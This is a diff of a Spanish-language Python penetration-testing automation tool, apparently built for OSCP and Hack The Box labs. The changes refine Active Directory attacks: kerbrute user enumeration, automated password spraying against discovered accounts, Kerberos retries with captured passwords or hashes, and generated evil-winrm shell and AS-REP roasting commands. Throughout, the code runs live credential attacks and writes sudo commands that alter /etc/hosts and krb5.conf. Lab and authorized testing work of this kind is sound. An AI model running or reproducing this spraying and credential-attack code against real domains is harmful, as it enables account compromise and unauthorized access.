@@ -144,6 +144,7 @@ Uso:
 import argparse
 import atexit
 import base64
+import calendar
 import collections
 import concurrent.futures
 import contextlib
@@ -1810,9 +1811,8 @@ def _cred_use_cmd(np, ip, user, secret, is_hash=False, port=None, use_krb=False,
             tgt_cmd = (f"impacket-getTGT {dom}/{uq} -hashes :{hv}" if is_hash
                        else f"impacket-getTGT {dom}/{uq}:{_url_sec(secret)}") + f" -dc-ip {ip}"
             return (f"{tgt_cmd}   # si falla con KRB_AP_ERR_SKEW (reloj desincronizado): sudo ntpdate {ip}\n"
-                    f"export KRB5CCNAME={shlex.quote(u + '.ccache')}\n"
-                    f"evil-winrm -i {target}{_ew_extra} -r {dom.upper()}   # shell por WinRM vía Kerberos: evil-winrm "
-                    "lee el ticket de KRB5CCNAME (ya exportado; vale en todas sus versiones) y el principal "
+                    f"KRB5CCNAME={shlex.quote(u + '.ccache')} evil-winrm -i {target}{_ew_extra} -r {dom.upper()}   # shell por WinRM vía Kerberos: evil-winrm "
+                    "lee el ticket de KRB5CCNAME (solo para ese comando; vale en todas sus versiones) y el principal "
                     "sale del ticket (NTLM restringido en el DC y nxc winrm no habla Kerberos)")
         return f"evil-winrm -i {ip}{_ew_extra} -u {uq} {auth}   # shell interactiva por WinRM con la credencial confirmada"
     if np == "smb":
@@ -3622,21 +3622,47 @@ def _is_ad_dns_artifact(host):
     return str(host).split(".", 1)[0].lower() in _AD_DNS_PARTITION_LABELS
 
 
-def _pick_ad_domain(domains, extra_domain=None, explicit=None):
+def _declared_ad_domain(services, host):
+    """El dominio AD que el propio objetivo declara, o None. En un dominio hijo, «las dos últimas
+    etiquetas» dan el del PADRE; y el 'Domain:' de LDAP de nmap sale del naming context de configuración,
+    que es el de la raíz del bosque: por eso manda antes el dominio de NTLM/SMB y el del nombre del equipo."""
+    blob = "\n".join([str(s) for p in services or [] for s in p.get("scripts", {}).values()] +
+                     [f"{p.get('banner', '')}\n{p.get('extrainfo', '')}" for p in services or []] +
+                     [str(v) for v in (host or {}).values()])
+    name_re = r"([a-z0-9_\-]+(?:\.[a-z0-9_\-]+)+)"
+    for field in ("DNS_Domain_Name", "Domain name"):
+        m = re.search(field + r":\s*" + name_re, blob, re.I)
+        if m:
+            return m.group(1).lower()
+    ldap = re.search(r"\bDomain:\s*([a-z0-9][a-z0-9.\-]*?\.[a-z][a-z0-9\-]*?[a-z])\d*\.?(?=[\s,)\]]|$)", blob, re.I)
+    ldap = ldap.group(1).lower() if ldap else None
+    netbios = netbios_computer_name(services or [], host or {})
+    if netbios:
+        for d in discover_domains(services, host or {}):
+            first, _, rest = d.partition(".")
+            if first == netbios.lower() and "." in rest and (not ldap or rest.endswith("." + ldap)):
+                return rest
+    return ldap
+
+
+def _pick_ad_domain(domains, extra_domain=None, explicit=None, declared=None):
     """Dominio AD del objetivo, por prioridad:
       1. `explicit` — lo que el operador dio con -D/--domain: manda siempre (un dominio real de
          examen tipo 'medtech.com' u 'oscp.exam' puede no descubrirse solo, y un nombre de
-         certificado ajeno no debe pisarlo; #G4).
-      2. el primer candidato de `domains` (lo descubierto en el propio objetivo) que ya es
+         certificado ajeno no debe pisarlo; #G4). No se recorta: puede ser un dominio hijo.
+      2. `declared`: el que el objetivo declara como suyo (ver _declared_ad_domain).
+      3. el primer candidato de `domains` (lo descubierto en el propio objetivo) que ya es
          dominio base.
-      3. `extra_domain` como último recurso (--vhost o el objetivo dado por nombre, p. ej.
+      4. `extra_domain` como último recurso (--vhost o el objetivo dado por nombre, p. ej.
          'dc01.oscp.exam' → 'oscp.exam'). Va DESPUÉS de lo descubierto porque --vhost puede ser
          un vhost web sin relación con el dominio AD.
     None si no hay ninguno (sin AD conocido todavía). Puro → testeable sin red."""
     def _as_dom(v):
         v = (v or "").strip().lower().rstrip(".")
         return base_domain(v) if "." in v and not v.replace(".", "").isdigit() else None
-    return (_as_dom(explicit)
+    given = (explicit or "").strip().lower().rstrip(".")
+    return ((given if _as_dom(given) else None)
+            or declared
             or next((d for d in domains if base_domain(d) == d), None)
             or _as_dom(extra_domain))
 
@@ -3654,12 +3680,21 @@ def _guess_dc_host(services, host, domains, ad_domain):
     sabía qué SPN pedir y fallaba con KDC_ERR_S_PRINCIPAL_UNKNOWN pese a tener una credencial
     válida por Kerberos."""
     netbios = netbios_computer_name(services, host)
-    if netbios and ad_domain:
-        return f"{netbios.lower()}.{ad_domain}"
-    if ad_domain:
-        return next((d for d in domains if base_domain(d) == ad_domain and d != ad_domain
-                     and not _is_ad_dns_artifact(d)), None)
-    return None
+    if not ad_domain:
+        return None
+    hosts = [d for d in domains if d.endswith("." + ad_domain) and not _is_ad_dns_artifact(d)
+             and not any(o.endswith("." + d) for o in domains)]   # el que tiene nombres debajo es un dominio
+    if netbios:
+        nb = netbios.lower()
+        if len(nb) >= 15:   # NetBIOS corta a 15: el nombre entero está en DNS_Computer_Name o en lo descubierto
+            blob = "\n".join([str(s) for p in services for s in p.get("scripts", {}).values()]
+                             + [str(v) for v in host.values()])
+            full = [m.lower().rstrip(".") for m in re.findall(r"DNS_Computer_Name:\s*(\S+)", blob)] + hosts
+            for d in full:
+                if d.startswith(nb) and d.endswith("." + ad_domain):
+                    return d
+        return f"{nb}.{ad_domain}"
+    return next(iter(sorted(hosts, key=lambda d: d.count("."))), None)
 
 
 INTERESTING = [
@@ -4580,7 +4615,19 @@ def _winrm_ntlm_only_indeterminate(np, out):
     return np == "winrm" and bool(_WINRM_NTLM_ONLY_RE.search(out or ""))
 
 
-def _nxc_kerberos_retry_cmd(nxc, np, ip, user, secret, is_hash, domain):
+# IPs que en este run NO parecen un DC (ver provided_creds_check): el nombre del dominio no se les puede
+# asociar ni en /etc/hosts ni en krb5.conf.
+_NOT_DC_IPS: set = set()
+
+
+def _looks_member_server(services):
+    """Windows con RPC (135) y sin Kerberos ni LDAP: un DC siempre los tiene. Con pocos puertos a la vista
+    (--port) no se afirma nada."""
+    ports = {p["port"] for p in services}
+    return 135 in ports and not ports & {88, 389, 636, 3268, 9389}
+
+
+def _nxc_kerberos_retry_cmd(nxc, np, ip, user, secret, is_hash, domain, port=None, dp=None):
     """Next-step CONCRETO para reintentar por Kerberos tras un STATUS_NOT_SUPPORTED (ver
     _ntlm_restricted_indeterminate). Confirmado en vivo, HTB Voleur ('ryan.naylor:HollowOct31Nyt'
     — credencial CORRECTA): lo que hace falta ANTES de que '-k' funcione es 1) /etc/krb5.conf con
@@ -4598,13 +4645,15 @@ def _nxc_kerberos_retry_cmd(nxc, np, ip, user, secret, is_hash, domain):
     dom = domain or "DOMINIO"
     realm = dom.upper()
     fqdn = f"NETBIOS-DEL-DC.{dom}"
+    dc_ip = "IP-DEL-DC" if ip in _NOT_DC_IPS else ip   # un servidor miembro no es el KDC
+    pflag = f" --port {port}" if port and dp and port != dp else ""
     return (
         "STATUS_NOT_SUPPORTED con NTLM puede significar NTLM restringido/deshabilitado en el DC "
         "('Network security: Restrict NTLM'), NO credencial inválida — reintenta por Kerberos "
         "(confirmado en vivo, HTB Voleur; la IP sola como target YA vale una vez hecho esto): "
-        f"echo '{ip} {fqdn} {dom}' | sudo tee -a /etc/hosts &&   # por si el DNS no resuelve {fqdn}\n"
-        f"sudo tee /etc/krb5.conf > /dev/null <<KRB5EOF && sudo ntpdate {ip} &&"
-        f" {nxc} {np} {ip} -u {shlex.quote(user)} {auth} -k\n"
+        f"echo '{dc_ip} {fqdn} {dom}' | sudo tee -a /etc/hosts &&   # por si el DNS no resuelve {fqdn}\n"
+        f"sudo tee /etc/krb5.conf > /dev/null <<KRB5EOF && sudo ntpdate {dc_ip} &&"
+        f" {nxc} {np} {ip} -u {shlex.quote(user)} {auth} -k{pflag}\n"
         f"[libdefaults]\n    default_realm = {realm}\n    dns_lookup_realm = false\n"
         "    dns_lookup_kdc = false\n\n"
         f"[realms]\n    {realm} = {{\n        kdc = {fqdn}\n        admin_server = {fqdn}\n    }}\n\n"
@@ -4748,7 +4797,8 @@ def maybe_setup_krb5(res, ip, domain, dc_host=None):
         return ok
 
 
-def _kerberos_fallback(res, nxc, np, ip, user, secret, is_hash, domain, local_auth, dc_host=None):
+def _kerberos_fallback(res, nxc, np, ip, user, secret, is_hash, domain, local_auth, dc_host=None,
+                       port=None, dp=None):
     """Tras un STATUS_NOT_SUPPORTED (ver _ntlm_restricted_indeterminate): arregla el problema
     SOLO en el momento, sin que el operador tenga que relanzar nada. 1) krb5.conf
     (maybe_setup_krb5, con backup si ya tenía contenido de otro realm); 2) reintenta la MISMA
@@ -4767,9 +4817,9 @@ def _kerberos_fallback(res, nxc, np, ip, user, secret, is_hash, domain, local_au
     reintento ya se hizo y fracasó también, así que el llamante debe tratarlo como credencial
     probablemente inválida (NTLM Y Kerberos de acuerdo), no como 'NTLM restringido, reintenta' —
     SALVO que `skew` sea True (ver abajo).
-    `skew`: el reintento con '-k' rechazó el ticket por KRB_AP_ERR_SKEW/'Clock skew too great'
-    (reloj local desincronizado con el DC) — el KDC nunca llegó a comprobar la credencial, así
-    que NO es un rechazo genuino y el llamante NO debe tratarlo como 'probablemente inválida'
+    `skew`: el reintento con '-k' falló por KRB_AP_ERR_SKEW/'Clock skew too great' (reloj local
+    desincronizado con el DC). La hora del AS-REQ va cifrada con la clave del usuario, así que ese
+    error suele salir solo con la credencial correcta: NO es un rechazo y el llamante NO debe tratarlo como 'probablemente inválida'
     (operator-reported en vivo, HTB Voleur, 2ª vez: «ryan.naylor» con password CORRECTA, 1er '-k'
     con KRB_AP_ERR_SKEW). _try_clock_sync ya corrió una vez al principio del footprint de
     Kerberos (fp_kerberos) — si para cuando se llega aquí el reloj ha vuelto a desviarse, se
@@ -4779,10 +4829,17 @@ def _kerberos_fallback(res, nxc, np, ip, user, secret, is_hash, domain, local_au
     `skew` primero."""
     if local_auth or not domain:
         return False, False, "", False, False
-    if not maybe_setup_krb5(res, ip, domain, dc_host):
+    if ip in _NOT_DC_IPS:
+        # Miembro: solo vale un krb5.conf ya preparado en este run para el DC de ese dominio
+        if not any(ok_ and d == domain and i != ip and i not in _NOT_DC_IPS
+                   for (i, d, _h), ok_ in list(_KRB5_SETUP_CACHE.items())):
+            return False, False, "", False, False
+    elif not maybe_setup_krb5(res, ip, domain, dc_host):
         return False, False, "", False, False
     auth = ["-H", secret] if is_hash else ["-p", secret]
     cmd = [nxc, np, ip, "-u", user] + auth + ["-k"]
+    pflag = ["--port", str(port)] if port and dp and port != dp else []
+    cmd += pflag
     rc, out = _run_capture_retry(cmd, timeout=40, quiet=True)
     out = out or ""
     ok = _nxc_login_ok(out)
@@ -4800,7 +4857,7 @@ def _kerberos_fallback(res, nxc, np, ip, user, secret, is_hash, domain, local_au
         pwn = bool(re.search(r"\(Pwn3d!\)", out))
         skew = not (ok or pwn) and bool(_KRB_SKEW_RE.search(out))
     shown_sec = ("-H " if is_hash else "-p ") + _sec_disp(secret, is_hash)
-    shown = f"{nxc} {np} {ip} -u {shlex.quote(user)} {shown_sec} -k"
+    shown = f"{nxc} {np} {ip} -u {shlex.quote(user)} {shown_sec} -k" + (f" {shlex.join(pflag)}" if pflag else "")
     _step(res, shown, ok or pwn, _mask_out(out, secret),
           note="reintento automático por Kerberos tras STATUS_NOT_SUPPORTED (krb5.conf propio + '-k'"
                + (", con resincronización del reloj (se detectó clock skew en el 1er intento)" if resynced else "") + ")")
@@ -4814,9 +4871,9 @@ def _kerberos_fallback(res, nxc, np, ip, user, secret, is_hash, domain, local_au
         res["findings"].append(("media",
             f"{np.upper()}: reintento por Kerberos de «{user}» NO CONCLUYENTE — reloj local "
             "desincronizado con el DC (KRB_AP_ERR_SKEW/clock skew), incluso tras re-sincronizar. "
-            "El KDC rechaza el ticket ANTES de comprobar la credencial: esto NO significa que sea "
-            "inválida — sincroniza el reloj a mano y repite."))
-        res["next"].append(f"sudo ntpdate {ip} && {shown}   # repite tras sincronizar el reloj (clock skew detectado)")
+            "El desfase suele salir solo cuando la contraseña es correcta (la hora va cifrada con la clave "
+            "del usuario): sincroniza el reloj y repite PRIMERO esta credencial."))
+        res["next"].insert(0, f"sudo ntpdate {ip} && {shown}   # repite tras sincronizar el reloj (clock skew: probablemente es correcta)")
     return ok, pwn, out, True, skew
 
 
@@ -13770,6 +13827,13 @@ def _kerbrute_run_pass(res, kb, ip, domain, wl, base):
         psfx = f" (PARCIAL — kerbrute ABORTÓ: {_kb_abort_why}; el pase NO se completó, relánzalo tras resolverlo)"
     else:
         psfx = ""
+    if partial:
+        res["failed"] = True                  # --resume lo repite y el ledger no lo da por comprobado
+        if not users:
+            res["findings"].append(("info",
+                f"Kerberos: enumeración de usuarios NO completada ({Path(wl).name}): "
+                + (f"timeout de {kb_timeout}s" if rc is None else f"kerbrute abortó, {_kb_abort_why}")
+                + " — que no salgan usuarios no significa que no los haya."))
     _step(res, f"kerbrute userenum -d {domain} --dc {ip} {wl}", bool(users) and not partial, out,
           note="enum de usuarios AD por Kerberos pre-auth (solo lectura, no bloquea cuentas)"
                + (" — CORTADO por timeout: lista PARCIAL" if rc is None
@@ -13792,9 +13856,8 @@ def _kerbrute_run_pass(res, kb, ip, domain, wl, base):
                 _merge_write_ad_users(base, users)
             except OSError as _swallowed:
                 warn(f"no pude guardar la lista de usuarios AD (ad_users.txt): {_swallowed}")
-        # El GetNPUsers -no-pass -usersfile se deja en next[] (paso manual disponible), pero NO
-        # vinculado al hallazgo con _attach_cmd: kerbrute ya volcó los AS-REP de las cuentas sin
-        # pre-auth que encontró, y la Fase 5d roastea con credenciales — no es un quick-win propio.
+        # El GetNPUsers -no-pass -usersfile se deja en next[] (paso manual), sin _attach_cmd. OJO: el
+        # kerbrute fijado (v1.0.3) no vuelca los AS-REP; sin credenciales queda como hueco (_asrep_not_checked).
         _kbu_cmd = f"{_impacket_suggest_bin('GetNPUsers')} {domain}/ -usersfile {_ad_users_path(base)} -no-pass -dc-ip {ip}   # AS-REP roast de los usuarios hallados (si la Fase 5d aún no tiene credenciales)"
         res["next"].append(_kbu_cmd)
     if noauth:
@@ -13912,7 +13975,49 @@ def _kerbrute_userenum(res, ip, domain, base):
             "   # OPT-IN enum exhaustiva: nombres reales de brechas (~624k → 20-30 min, viene con el paquete 'seclists'). "
             "NO se lanza solo; si lo quieres automático pásalo con --userenum-wordlist <ruta>. Regla: las listas "
             "gigantes de brechas son para spraying/web, no para el userenum rápido por defecto.")
+    else:
+        _partial2 = False
+    _mark_partial_userenum(base, _partial or _partial2)
     return bool(found_any)
+
+
+def _partial_userenum_path(base):
+    return Path(base) / ".ad_users_kerbrute_parcial"
+
+
+def _mark_partial_userenum(base, partial):
+    """Un userenum cortado deja ad_users.txt a medias: se apunta qué usuarios hay para que un run
+    posterior no lo dé por suficiente."""
+    if not base:
+        return
+    try:
+        if partial:
+            _partial_userenum_path(base).write_text("\n".join(_read_ad_users_ad_only(base)) + "\n", encoding="utf-8")
+        else:
+            _partial_userenum_path(base).unlink(missing_ok=True)
+    except OSError as _swallowed:
+        _dbg('no pude marcar el userenum parcial', _swallowed)
+
+
+def _complete_ad_users(base):
+    """Usuarios AD conocidos, salvo que TODOS vengan de un userenum cortado (entonces [])."""
+    users = _read_ad_users_ad_only(base) if base else []
+    if not users:
+        return users
+    try:
+        cut = {l.strip().lower() for l in
+               _partial_userenum_path(base).read_text(encoding="utf-8", errors="replace").splitlines()}
+    except OSError:
+        return users
+    return [] if all(u.lower() in cut for u in users) else users
+
+
+def _asrep_not_checked(res, base):
+    """kerbrute v1.0.3 (el fijado) da un AS-REP por «VALID USERNAME» y no vuelca hash: sin credenciales,
+    las cuentas sin preautenticación quedan sin comprobar."""
+    if _read_ad_users_ad_only(base) and not any("AS-REP ya volcados" in t for _s, t in res["findings"]):
+        _add_gap(res, "AS-REP roasting sin credenciales: NO comprobado (kerbrute v1.0.3 no distingue las cuentas "
+                      "sin preautenticación). Lanza el GetNPUsers -no-pass -usersfile de los siguientes pasos.")
 
 
 def _parse_kerbrute_spray(out):
@@ -14035,6 +14140,15 @@ def _merge_spray_footprint(old, new):
     return merged
 
 
+# Nacen deshabilitadas (kerbrute --safe las toma por un bloqueo y aborta) o no tiene sentido rociarlas
+_NO_SPRAY_RE = re.compile(r"(?i)^(?:krbtgt(?:_\d+)?|guest|invitado|defaultaccount|wdagutilityaccount)$|\$$")
+_KB_REVOKED_RE = re.compile(r"\[!\]\s*(.+?)@[^\s:@]+:.*?-\s*USER LOCKED OUT")
+_KB_SKEW_LINE_RE = re.compile(r"\[!\]\s*(.+?)@[^\s:@]+:.*?(?:KRB_AP_ERR_SKEW|[Cc]lock skew too great)")
+_KB_TESTED_RE = re.compile(r"Done!\s*Tested\s+(\d+)\s+logins")
+# Lo que añade '-v': un rechazo normal por línea, que solo llenaría el informe
+_KB_NOISE_RE = re.compile(r"(?m)^.*\[!\].* - (?:Invalid password|User does not exist).*\n?")
+
+
 def _spray_phase(ip, domain, base, services, done=None):
     """Fase de password spraying AUTOMÁTICO (--spray): rocía la(s) contraseña(s) dada(s) contra
     los usuarios AD que palantir YA descubrió en vivo (<base>/ad_users.txt), con
@@ -14076,6 +14190,19 @@ def _spray_phase(ip, domain, base, services, done=None):
         seen = {r.get("salt") for r in done}
         done += [r for r in journal if r.get("salt") not in seen]
     res["sprayed"] = done
+    revoked = {str(u).lower() for r in done for u in r.get("revocadas", [])}
+    all_users = users
+    users = [u for u in all_users if not _NO_SPRAY_RE.search(u) and u.lower() not in revoked]
+    excluded = [u for u in all_users if u not in users]
+    if excluded:
+        res["findings"].append(("info",
+            f"Password spraying: {len(excluded)} cuenta(s) fuera del spray (deshabilitadas por defecto, de equipo o "
+            "ya rechazadas por el KDC): " + ", ".join(excluded[:10]) + (" …" if len(excluded) > 10 else "")))
+    if not users:
+        return res, []
+    # Lo del reloj va a un dict aparte: se añade al final, detrás de los pasos del spray
+    clock = None
+    attempts, clean = 0, True
 
     def _cut_finding():
         txt = ("Password spraying INCOMPLETO: un intento se cortó a mitad y parte de los usuarios puede no "
@@ -14096,6 +14223,9 @@ def _spray_phase(ip, domain, base, services, done=None):
         elif not RESUME and _sprayed_users(journal, pw):
             warn("Esa contraseña ya se roció en un run anterior (spray_history.json): repetirla cuenta como "
                  "otro login fallido por usuario.")
+        if pending and clock is None:
+            clock = {"findings": [], "next": [], "steps": [], "missing": []}
+            _try_clock_sync(clock, ip)
         if not pending:
             info(f"[--resume] {_sec_disp(pw)} ya se roció contra los {len(users)} usuarios: NO se repite "
                  "(evita bloqueos).")
@@ -14104,19 +14234,32 @@ def _spray_phase(ip, domain, base, services, done=None):
         if already:
             info(f"[--resume] {len(users) - len(pending)} usuario(s) ya rociados con esa contraseña: solo "
                  f"pruebo los {len(pending)} nuevos.")
+        if len(pending) != len(all_users):
             userfile = str(Path(base) / "spray_users_pendientes.txt")
             Path(userfile).write_text("\n".join(pending) + "\n", encoding="utf-8")
-        info(f"kerbrute passwordspray -d {domain} --dc {ip} {userfile} {_sec_disp(pw)} --safe   ({len(pending)} usuarios)")
+        info(f"kerbrute passwordspray -d {domain} --dc {ip} -v {userfile} {_sec_disp(pw)} --safe   ({len(pending)} usuarios)")
         record = dict(_spray_record(pw, pending), incompleto=True)
         journal.append(record)
         _spray_journal_write(base, journal)
-        rc, out = run_capture([kb, "passwordspray", "-d", domain, "--dc", ip, userfile, pw, "--safe"],
+        # -v: sin él kerbrute calla el desfase de reloj, que sale justo con la contraseña buena
+        rc, out = run_capture([kb, "passwordspray", "-d", domain, "--dc", ip, "-v", userfile, pw, "--safe"],
                               timeout=1800, quiet=True)
         locked = bool(re.search(r"LOCKED OUT|safe mode", out, re.I))
         # Se anota como rociada si terminó; tras un BLOQUEO también (nunca volver a golpear esas cuentas).
         # Cortada por timeout (rc None con salida) hubo intentos: se anota como incompleta. Solo un fallo
         # que kerbrute reporta (red/realm) o no haber podido lanzarlo deja que se reintente.
-        if locked or (rc == 0 and not re.search(r"aborting", out, re.I)):
+        tm = _KB_TESTED_RE.search(out)
+        tested = pending[:int(tm.group(1))] if tm else pending
+        gone = list(dict.fromkeys(_KB_REVOKED_RE.findall(out)))
+        skewed = list(dict.fromkeys(_KB_SKEW_LINE_RE.findall(out)))
+        if locked:
+            # kerbrute recorre la lista en orden: con «Tested N» se sabe a quién llegó; sin esa línea, a todos
+            record["users"] = tested + [u for u in gone if u not in tested]
+            record["revocadas"] = gone
+            record["incompleto"] = not tm
+            done.append(record)
+            res["failed"] = True
+        elif rc == 0 and not re.search(r"aborting", out, re.I):
             record["incompleto"] = False
             done.append(record)
         else:
@@ -14126,10 +14269,16 @@ def _spray_phase(ip, domain, base, services, done=None):
             else:
                 journal.remove(record)
             res["failed"] = True
+        attempts += len(tested) if record in done else 0
+        if skewed:
+            # Ese error no suma intentos fallidos: se dejan sin anotar para que --resume los repita
+            record["users"] = [u for u in record["users"] if u not in skewed]
+            res["failed"] = True
+        clean = clean and record in done and not (locked or skewed) and not res.get("failed")
         _spray_journal_write(base, journal)
         valid = _parse_kerbrute_spray(out)
-        shown = _mask_out(out, pw)
-        _step(res, f"kerbrute passwordspray -d {domain} --dc {ip} {userfile} {_sec_disp(pw)} --safe", bool(valid), shown,
+        shown = _mask_out(_KB_NOISE_RE.sub("", out), pw)
+        _step(res, f"kerbrute passwordspray -d {domain} --dc {ip} -v {userfile} {_sec_disp(pw)} --safe", bool(valid), shown,
               note="password spraying con --safe contra los usuarios descubiertos (pre-auth fallida = login fallido → posible bloqueo)")
         for usr in valid:
             good(f"  ✓ Password spraying VÁLIDO: {usr} : {pw}")   # en pantalla; el informe la enmascara solo con --hide-secrets
@@ -14151,10 +14300,20 @@ def _spray_phase(ip, domain, base, services, done=None):
         # Aborting...") o realm equivocado ("...Wrong Realm... Aborting..."). Antes la regex
         # 'lockout|aborting' marcaba CUALQUIER abort como bloqueo, así que sobre un túnel flaky un
         # abort de RED se reportaba como "cuentas bloqueadas" (falso, #35). Se distingue la causa.
+        if skewed:
+            _who = ", ".join(skewed[:15]) + (" …" if len(skewed) > 15 else "")
+            _head = ("Password spraying NO CONCLUYENTE: el KDC rechazó TODOS los intentos por desfase de reloj (" + _who + ")"
+                     if len(skewed) == len(pending) > 1 else
+                     "Password spraying NO CONCLUYENTE: contraseña PROBABLEMENTE correcta (desfase de reloj, que sale "
+                     "tras validarla) para " + _who)
+            res["findings"].append(("media", _head + " — sincroniza el reloj y repite con --resume."))
+            res["next"].insert(0, f"sudo ntpdate {ip}   # y repite el mismo comando de palantir con --resume (clock skew en el spray)")
         if locked:
-            res["failed"] = True
-            _lock_f = ("Password spraying: kerbrute ABORTÓ por BLOQUEO detectado (--safe) — revisa qué cuentas "
-                "quedaron bloqueadas antes de seguir rociando.")
+            _lock_f = ("Password spraying: kerbrute ABORTÓ por BLOQUEO o cuenta deshabilitada/caducada (--safe; el KDC "
+                       "da el mismo CLIENT_REVOKED en los tres casos)"
+                       + (f" en «{', '.join(gone)}»" if gone else "")
+                       + f". Probados {len(tested) if tm else '?'} de {len(pending)} usuarios: spray INCOMPLETO. Revisa la "
+                       "política y qué cuentas quedaron bloqueadas antes de seguir rociando.")
             res["findings"].append(("alta", _lock_f))
             _attach_cmd(res, _lock_f, [
                 f"nxc smb {ip} -u <cred_válida> -p <pass> --pass-pol   # mira Lockout threshold/duration: PARA de rociar y espera a que se desbloqueen (no quemes más cuentas)"])
@@ -14167,6 +14326,13 @@ def _spray_phase(ip, domain, base, services, done=None):
                 f"Password spraying: kerbrute ABORTÓ ({_why}) — NO es un bloqueo; revisa túnel/dominio "
                 "y reláncalo. El spray NO se completó."))
             break
+    if attempts and clean and not all_hits:
+        res["findings"].append(("info",
+            f"Password spraying: {attempts} intento(s) ({len(users)} usuario(s), {len(SPRAY_PASSWORDS)} "
+            "contraseña(s)), 0 aciertos."))
+    if clock:
+        for key, val in clock.items():
+            res[key].extend(val)
     return res, all_hits
 
 
@@ -14200,7 +14366,7 @@ def fp_kerberos(ip, ports, services, host, deep, domain=None, base=None, has_cre
     _try_clock_sync(res, ip)
     asrep_ya_sugerido = False
     if domain:
-        _known_users = _read_ad_users_ad_only(base) if base else []
+        _known_users = _complete_ad_users(base)
         if _known_users:
             res["findings"].append(("info",
                 f"Kerberos: ya hay {len(_known_users)} usuario(s) AD conocidos (SMB/LDAP con sesión "
@@ -14224,6 +14390,8 @@ def fp_kerberos(ip, ports, services, host, deep, domain=None, base=None, has_cre
             f"kerbrute userenum -d DOMINIO --dc {ip} /usr/share/seclists/Usernames/xato-net-10-million-usernames-dup.txt"
             "   # OPT-IN enum exhaustiva (~624k → 20-30 min, paquete 'seclists'): NO se lanza por defecto. "
             "Las listas gigantes de brechas son para spraying/web, no para el userenum rápido.")
+    if domain and base and not has_creds:
+        _asrep_not_checked(res, base)
     res["next"] += [
         f"kerbrute passwordspray -d {domain or 'DOMINIO'} --dc {ip} {_ad_users_path(base)} 'Welcome1' --safe   # spray 1 pass contra los usuarios hallados (OJO: pre-auth fallida SÍ cuenta como login fallido → lockout; --safe aborta si detecta una cuenta bloqueada)",
     ]
@@ -14269,7 +14437,9 @@ def _run_deferred_kerbrute_fallback(footprints):
         pending = f.pop("_pending_kerbrute", None)
         if not pending:
             continue
-        if _read_ad_users_ad_only(pending["base"]):
+        if _complete_ad_users(pending["base"]) or (
+                _read_ad_users_ad_only(pending["base"])
+                and any(_AD_USERLIST_RE.match(str(t)) for x in footprints for _s, t in x.get("findings", []))):
             if (any("usuarios cortada" in g and "cuentas locales" not in g for x in footprints for g in x.get("gaps", []))
                     and not any(_AD_USERLIST_RE.match(str(t)) for x in footprints for _s, t in x.get("findings", []))):
                 f["findings"].append(("info",
@@ -14282,6 +14452,7 @@ def _run_deferred_kerbrute_fallback(footprints):
             continue
         asrep_ya = _kerbrute_userenum(f, pending["ip"], pending["domain"], pending["base"])
         if asrep_ya:
+            _asrep_not_checked(f, pending["base"])
             # Mismo de-dup que ya hace fp_kerberos con asrep_ya_sugerido: si kerbrute SÍ
             # encuentra usuarios ahora, su propio next-step de AS-REP roast ("de los usuarios
             # hallados") ya cubre lo que el next-step genérico de Fase 5 ("1 intento por
@@ -14577,7 +14748,8 @@ def _footprint_failed(out, proto, ports, exc, base):
 
 
 def footprint_services(ip, services, host, extra_domain, deep, webs_fp, base=None, has_creds=False,
-                       no_vhost_fuzz=False, vhost_wordlist=None, on_web=None):
+                       no_vhost_fuzz=False, vhost_wordlist=None, on_web=None,
+                       explicit_domain=None):
     """Agrupa los puertos abiertos por protocolo y lanza su footprint una sola vez.
 
     `webs_fp`: puertos web ya deduplicados por espejo (80→443, 8080→8443…; ver
@@ -14615,9 +14787,8 @@ def footprint_services(ip, services, host, extra_domain, deep, webs_fp, base=Non
     # Dominio AD (apex) para el kerbrute userenum de fp_kerberos: el --vhost/hostname dado, o
     # el primer dominio base descubierto (file01.nexura.htb → nexura.htb). discover_domains ya
     # corrió aquí arriba (para whois/crt.sh), así que no cuesta nada reusarlo.
-    _all_doms = sorted(set(domains) | ({extra_domain} if extra_domain else set()))
-    ad_domain = next((d for d in _all_doms if base_domain(d) == d), None) or (
-        base_domain(extra_domain) if extra_domain else None)
+    ad_domain = _pick_ad_domain(domains, extra_domain, explicit_domain,
+                                declared=_declared_ad_domain(services, host))
     if not buckets and not webs_fp and not (domains or extra_domain):
         return [], {}
     phase("Fase 5 — footprinting por protocolo",
@@ -19270,6 +19441,49 @@ def _count_roast_file(path):
 _KRB_SKEW_RE = re.compile(r"KRB_AP_ERR_SKEW|[Cc]lock skew too great", re.I)
 
 
+_CLOCK_SYNCED_MARK = "Reloj local sincronizado automáticamente con el DC"
+
+
+def _dedup_clock_finding(footprints):
+    """Cada bloque que sincroniza el reloj lo anota: en el informe del host basta una vez."""
+    seen = False
+    for f in footprints:
+        keep = []
+        for sev, text in f.get("findings", []):
+            if str(text).startswith(_CLOCK_SYNCED_MARK):
+                if seen:
+                    continue
+                seen = True
+            keep.append((sev, text))
+        f["findings"] = keep
+
+
+def _dc_clock_offset(ip):
+    """Segundos que el reloj del DC va por delante del local (currentTime del rootDSE, lectura anónima y
+    sin privilegios), o None si no se pudo leer."""
+    if not have("ldapsearch"):
+        return None
+    _rc, out = run_capture(["ldapsearch", "-x", "-LLL", "-o", "nettimeout=5", "-H", f"ldap://{ip}",
+                            "-s", "base", "-b", "", "currentTime"], timeout=10, quiet=True)
+    m = re.search(r"(?mi)^currentTime:\s*(\d{14})", out or "")
+    if not m:
+        return None
+    try:
+        return round(calendar.timegm(time.strptime(m.group(1), "%Y%m%d%H%M%S")) - time.time())
+    except ValueError:
+        return None
+
+
+def _suggest_faketime(res, ip):
+    """Sin ntpdate que funcione: cuánto es el desfase y cómo lanzar un comando sin tocar el reloj."""
+    off = _dc_clock_offset(ip)
+    if off is None or abs(off) < 60:
+        return
+    res["next"].append(
+        f"faketime -f '{off:+d}s' <comando Kerberos>   # el reloj del DC va {off:+d}s respecto al tuyo "
+        "(currentTime del rootDSE): alternativa si no puedes cambiar la hora (paquete 'faketime')")
+
+
 def _try_clock_sync(res, ip):
     """Sincroniza el reloj LOCAL con el del DC ANTES de cualquier comando Kerberos (kerbrute,
     GetNPUsers, GetUserSPNs…) de aquí en adelante. Antes esto SOLO se sugería como next-step
@@ -19285,6 +19499,7 @@ def _try_clock_sync(res, ip):
         res["next"].append(
             f"sudo ntpdate {ip}   # instala ntpdate y sincroniza tu reloj con el del DC ANTES de lo de abajo — "
             "Kerberos rechaza tickets si hay >5min de diferencia (MaxClockSkew por defecto)")
+        _suggest_faketime(res, ip)
         return False
     # SIN '-u': en el ntpdate de ntpsec (Kali actual, un wrapper de ntpdig) el flag '-u' hace
     # 'no eligible servers' y la sincronización falla; sin él funciona. En el ntpdate clásico '-u'
